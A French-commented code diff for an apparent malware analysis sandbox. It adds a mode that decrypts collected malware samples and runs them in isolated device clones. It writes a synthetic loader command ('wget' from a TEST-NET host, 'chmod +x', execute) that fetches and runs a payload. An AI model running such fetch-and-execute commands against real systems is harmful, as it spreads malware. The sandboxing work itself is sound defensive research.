@@ -32,6 +32,7 @@ from pathlib import Path
 
 from sas_banc import rejeu as rj
 from sas_banc import traces
+from sas_banc import zipae
 from sas_banc.contacts import analyser_pcap, lire_c2_groupes
 from sas_banc.diff import persistant
 
@@ -40,9 +41,12 @@ from sas_banc.traces import _CONNECT4
 from . import autorise, c2, geste, modeles, rejeu_reseau, scenario
 from .clone import MOTIF_ID, Chemins, Clone, ErreurDevicelab, ctl, ctl_flux, orphelins
 
-__all__ = ["ErreurDevicelab", "passer", "passer_capture", "passer_rejeu", "passer_emule", "nettoyer", "audit", "est_tor", "MODELES"]
+__all__ = ["ErreurDevicelab", "passer", "passer_capture", "passer_rejeu", "passer_emule", "passer_detonation",
+           "charge_collectee", "nettoyer", "audit", "est_tor", "MODELES"]
 
 MODELES = Path("/etc/secubox/devicelab/modeles.d")
+# Marqueur de banc (gk6) : la détonation d'une charge réelle n'est permise que là où ce fichier existe.
+MARQUEUR_BANC = Path(os.environ.get("SBX_DEVICELAB_BANC", "/etc/secubox/devicelab/banc"))
 # Décor du sas telnet (clé de sas_banc.rejeu.UNAME_DECOR) → arch d'un modèle. Un décor absent = arch_incompatible.
 ARCH_DECOR = {"arm5": "arm", "arm6": "arm", "arm7": "arm", "armv7": "arm", "aarch64": "aarch64",
               "mips": "mips", "mipsel": "mipsel"}
@@ -607,6 +611,41 @@ def _charges_de_session(info: dict) -> list[tuple[str, int, str]]:
     return vus[:CATALOGUE_TIRE_MAX]
 
 
+BANC_PASSAGES = Path(os.environ.get("SBX_SAS_BANC_PASSAGES", "/var/lib/secubox-sas-banc/passages"))
+CHARGE_COLLECTEE_MAX = 20 << 20
+_RE_SHA = re.compile(r"[0-9a-f]{64}")
+
+
+def charge_collectee(sha: str, banc: Path | None = None) -> bytes | None:
+    """#4666 Partie C : octets BRUTS d'une charge COLLECTÉE (charges/<sha>.zip du banc, WinZip-AES « infected »,
+    entrée nommée <sha>), par son sha256. Parcourt les passages du banc (bornés 400, 20 Mio/charge), déchiffre via
+    sas_banc.zipae, REVÉRIFIE le sha du contenu brut. Rien si introuvable / trop gros / sha non concordant. Aucune
+    exécution ici : les octets sont seulement rendus (le ctl root les posera dans le catalogue hors-ligne du clone)."""
+    if not _RE_SHA.fullmatch(sha or ""):
+        return None
+    base = banc or BANC_PASSAGES
+    try:
+        ids = sorted((n for n in os.listdir(base) if len(n) == 23), reverse=True)[:400]
+    except OSError:
+        return None
+    for n in ids:
+        f = base / n / "charges" / (sha + ".zip")
+        try:
+            st = os.lstat(f)
+            if not stat.S_ISREG(st.st_mode) or st.st_size > CHARGE_COLLECTEE_MAX + (1 << 16):
+                continue
+            donnees = f.read_bytes()
+        except OSError:
+            continue
+        try:
+            _, brut = zipae.lire(donnees)
+        except (zipae.ZipInvalide, ValueError, OSError):
+            continue
+        if len(brut) <= CHARGE_COLLECTEE_MAX and hashlib.sha256(brut).hexdigest() == sha:
+            return brut
+    return None
+
+
 def _tirer_catalogue(info: dict, ident: str) -> list[dict]:
     """Jamais bloquant : une charge absente du banc laisse le puits répondre comme avant (relais ou refus)."""
     res = []
@@ -628,6 +667,105 @@ def _duree_observation(rapport: dict, clone) -> float:
     if not rapport.get("catalogue"):
         return 0.0
     return max(0.0, min(OBSERVATION_APRES_REJEU, clone.restant() - RESERVE_REDEMARRAGE))
+
+
+# ---------- détonation d'une charge collectée (#4666, Partie C) : boucle LOCALE fermée, gk6 uniquement ----------
+def _decor_pour_arch(arch: str) -> str | None:
+    """Un décor de session (clé de ARCH_DECOR) dont l'arch == `arch` ; None si aucune (modèle d'arch non détonable)."""
+    for decor, a in ARCH_DECOR.items():
+        if a == arch:
+            return decor
+    return None
+
+
+def _nom_detonation(sha: str) -> str:
+    """Nom de fichier déterministe de la charge dans le catalogue du clone (motif catalogue, ≤ 64), PARTAGÉ entre le
+    chargeur synthétisé et le ctl root qui pose la charge."""
+    return "sbxd-" + sha[:24]
+
+
+def ecrire_session_detonation(session: Path, modele: modeles.Modele, nom: str) -> None:
+    """Session JSONL synthétique : décor compatible + UNE commande chargeur (wget → chmod → exec de <nom>). L'hôte
+    (TEST-NET-1, documentation) est intercepté par le puits, qui sert <nom> depuis le catalogue HORS-LIGNE du clone ;
+    aucune sortie Internet. Refus `arch_incompatible` si le modèle n'a pas de décor correspondant."""
+    decor = _decor_pour_arch(modele.arch)
+    if decor is None:
+        audit("devicelab_refus", "-", "arch_incompatible")
+        raise ErreurDevicelab("arch_incompatible")
+    t = time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime())
+    loader = f"cd /tmp; wget http://192.0.2.1/{nom} -O {nom}; chmod +x {nom}; ./{nom}"
+    lignes = [json.dumps({"type": "debut", "session": session.stem, "decor": decor, "t": t}),
+              json.dumps({"type": "commande", "commande": loader, "t": t})]
+    _ecrire_atomique(session, "\n".join(lignes) + "\n", 0o640)
+
+
+def _poser_detonation(ident: str, sha: str, nom: str) -> bool:
+    """Pose root de la charge collectée dans le catalogue hors-ligne du clone (ctl `detonation-poser`, gk6 only)."""
+    try:
+        return ctl("detonation-poser", ident, sha, nom, delai=60).returncode == 0
+    except (OSError, subprocess.SubprocessError):
+        return False
+
+
+def passer_detonation(modele_nom: str, sha: str, ident: str | None = None, duree: int | None = None,
+                      chemins: Chemins | None = None, repertoire_modeles: Path | None = None, poser=None) -> Path:
+    """#4666 Partie C : détonation d'une charge COLLECTÉE (sha256) dans un clone du modèle choisi, en BOUCLE LOCALE
+    fermée — puits en simulateur « rien » (C2 + répondeur DHT privé), AUCUN relais, aucune sortie Internet. Le ctl
+    root pose la charge déchiffrée dans le catalogue hors-ligne du clone (`poser`), le chargeur synthétisé la
+    télécharge et l'exécute, et on observe la chaîne. Même sûreté que les autres passages (verrou, preuve
+    d'isolement, `_Coupeur`, échéance dure). gk6 uniquement (vérifié par le ctl root)."""
+    if not _RE_SHA.fullmatch(sha or ""):
+        audit("devicelab_refus", "-", "charge_invalide")
+        raise ErreurDevicelab("charge_invalide")
+    if not MARQUEUR_BANC.exists():
+        # gk2 ne détone JAMAIS : refus précoce avant tout clone/chargeur (le ctl root garde aussi).
+        audit("devicelab_refus", "-", "hors_banc")
+        raise ErreurDevicelab("hors_banc")
+    if ident is None:
+        ident = time.strftime("%Y%m%d%H%M%S", time.gmtime()) + "-" + secrets.token_hex(4)
+    if not isinstance(ident, str) or not MOTIF_ID.fullmatch(ident):
+        audit("devicelab_refus", "-", "passage_invalide")
+        raise ErreurDevicelab("passage_invalide")
+    c = chemins or Chemins()
+    nom = _nom_detonation(sha)
+    session = c.run / ("detonation-" + ident + ".jsonl")
+    c.run.mkdir(parents=True, exist_ok=True)
+    fd = os.open(c.verrou, os.O_RDWR | os.O_CREAT | os.O_NOFOLLOW, 0o600)
+    try:
+        _verrouiller(fd)
+        raison = "refus"
+        try:
+            _purger_c2(c)
+            nettoyer(c)
+            _preuve_isolement(c, ident)
+            _refuser_si_coupe(c, ident)
+            tous = modeles.charger(repertoire_modeles or MODELES)
+            modele = tous.get(modele_nom)
+            if modele is None:
+                audit("devicelab_refus", ident, "modele_inconnu")
+                raise ErreurDevicelab("modele_inconnu")
+            ecrire_session_detonation(session, modele, nom)
+            modele, info, duree = _preparer(modele_nom, session, duree, repertoire_modeles)
+            c2.ecrire_reglage(c.run, "rien")  # boucle locale : simulateur C2 + répondeur DHT privé, aucun relais
+
+            def poser_catalogue(ident_p: str, dossier: Path) -> list[dict]:
+                return [{"nom": nom, "sha256": sha}] if (poser or _poser_detonation)(ident_p, sha, nom) else []
+
+            audit("devicelab_passage", ident, "detonation")
+            raison = "erreur"
+            with _Coupeur(c, ident) as coupeur:
+                dossier = _passer_verrouille(c, modele, info, duree, session, ident=ident,
+                                             mode_rapport="detonation", poser_catalogue=poser_catalogue)
+            raison = "proprietaire" if coupeur.coupe else "fin_passage"
+            return dossier
+        finally:
+            _desarmer(c, ident, raison)
+            try:
+                session.unlink()
+            except OSError:
+                pass
+    finally:
+        os.close(fd)
 
 
 RELEVE_PROCESSUS = 5.0  # s entre deux relevés des processus du clone pendant l'observation de la charge
@@ -806,7 +944,8 @@ def _evaluer_execution(rapport: dict, clone, veille, fin: float, dossier: Path |
 
 def _passer_verrouille(c: Chemins, modele: modeles.Modele, info: dict, duree: int, session: Path,
                        ident: str | None = None, c2_dest: str | None = None, empreinte: str | None = None,
-                       rejeu: dict | None = None, emule: dict | None = None) -> Path:
+                       rejeu: dict | None = None, emule: dict | None = None,
+                       mode_rapport: str | None = None, poser_catalogue=None) -> Path:
     """`c2_dest` = destination C2 armée (capture vivante, mode 1) ; None = passage du lot 1 (aucun relais).
     `rejeu` (mode 2) = {"script": chemin relatif, "source": passage source ou None} : même canal armé, AUCUN relais.
     `emule` (mode 3, avec `rejeu`) = {"gestes": guichet, "entrees": etat_courant du catalogue} : phase émulée après
@@ -822,6 +961,8 @@ def _passer_verrouille(c: Chemins, modele: modeles.Modele, info: dict, duree: in
                      "echeance": False, "services_lies": None, "services_lies_apres_redemarrage": None,
                      "redemarrage": False, "pcap": False, "scenario": None, "fichiers": [], "persistance": [], "persistance_statut": None,
                      "couche_haute_tronquee": None, "executions": [], "contacts_groupes": [], "c2_groupes": []}
+    if mode_rapport:
+        rapport["mode"] = mode_rapport
     if c2_dest:
         rapport.update(mode="capture_vivante", c2_destination=c2_dest, c2_relais_connexions=None,
                        c2_relais_apres_redemarrage=None, rappel_c2_apres_redemarrage=False,
@@ -839,7 +980,9 @@ def _passer_verrouille(c: Chemins, modele: modeles.Modele, info: dict, duree: in
     trace = trace2 = None
     try:
         _ecrire_atomique(c.passage_courant, ident + "\n", 0o644)
-        rapport["catalogue"] = _tirer_catalogue(info, ident)
+        # Détonation (#4666) : la charge collectée est POSÉE hors-ligne dans le catalogue du clone par le ctl root
+        # (poser_catalogue), car elle n'est pas dans le catalogue du banc (seulement chiffrée dans charges/<sha>.zip).
+        rapport["catalogue"] = poser_catalogue(ident, dossier) if poser_catalogue else _tirer_catalogue(info, ident)
         clone.creer(modele.nom)
         avant, etat_avant = clone.couche_haute()  # relevé AVANT l'attaque (clone jamais démarré) : base de la persistance
         # Preuve refaite JUSTE AVANT le démarrage (table nft rechargée, pont ou puits tombés pendant la création).
